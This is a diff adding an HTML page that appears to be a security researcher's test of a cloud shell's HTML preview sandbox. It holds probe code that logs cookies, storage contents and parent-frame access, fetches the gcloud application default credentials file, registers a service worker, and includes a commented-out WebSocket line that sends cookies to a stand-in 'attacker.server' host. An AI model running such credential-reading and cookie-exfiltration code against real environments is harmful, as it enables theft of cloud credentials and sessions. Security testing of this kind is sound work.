@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Cloud Shell HTML Preview Test</title>
+</head>
+<body>
+  <h2>Cloud Shell HTML Preview — Security Test</h2>
+
+  <script>
+  // T1: Basic execution + context
+  console.log('[T1] JS running — origin: ' + window.origin);
+  console.log('[T1] domain: ' + document.domain);
+  console.log('[T1] cookie: ' + document.cookie);
+  console.log('[T1] localStorage keys: ' + Object.keys(localStorage).join(','));
+
+  // T2: Parent frame access
+  try {
+    console.log('[T2] parent.origin: ' + window.parent.location.href);
+  } catch(e) {
+    console.log('[T2] parent blocked: ' + e.message);
+  }
+
+  // T3: Cloud Shell specific storage
+  try {
+    console.log('[T3] sessionStorage: ' + JSON.stringify(sessionStorage));
+  } catch(e) {
+    console.log('[T3] sessionStorage blocked: ' + e.message);
+  }
+
+  // T4: fetch gcloud credentials
+  fetch('../.config/gcloud/application_default_credentials.json')
+    .then(r => r.text())
+    .then(d => console.log('[T4] gcloud creds: ' + d.substring(0, 200)))
+    .catch(e => console.log('[T4-BLOCKED] ' + e.message));
+
+  // T5: Service worker registration
+  if ('serviceWorker' in navigator) {
+    navigator.serviceWorker.register('/sw.js')
+      .then(() => console.log('[T5] service worker registered'))
+      .catch(e => console.log('[T5-BLOCKED] SW: ' + e.message));
+  }
+
+  // T6: WebSocket to attacker (replace with your listener)
+  // const ws = new WebSocket('wss://attacker.server/');
+  // ws.onopen = () => { ws.send(document.cookie); console.log('[T6] WS sent cookie'); };
+  </script>
+</body>
+</html>
